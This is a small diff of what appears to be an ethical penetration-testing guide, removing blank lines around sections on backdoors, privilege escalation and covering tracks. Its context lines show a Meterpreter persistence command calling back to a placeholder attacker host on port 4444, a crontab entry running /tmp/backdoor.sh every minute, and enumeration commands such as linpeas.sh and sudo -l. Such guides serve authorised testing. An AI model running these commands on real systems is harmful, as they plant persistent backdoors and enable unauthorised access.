@@ -3,7 +3,6 @@
 Establish persistent access:
 
 **Backdoors**
-
 ```bash
 # Meterpreter persistence
 meterpreter> run persistence -X -i 30 -p 4444 -r attacker.ip
@@ -16,7 +15,6 @@ echo "* * * * * /tmp/backdoor.sh" >> /etc/crontab
 ```
 
 **Privilege Escalation**
-
 ```bash
 # Linux enumeration
 linpeas.sh
@@ -34,7 +32,6 @@ sudo -l
 ```
 
 **Covering Tracks (Ethical Context)**
-
 - Document all actions taken
 - Maintain logs for reporting
 - Avoid unnecessary system changes
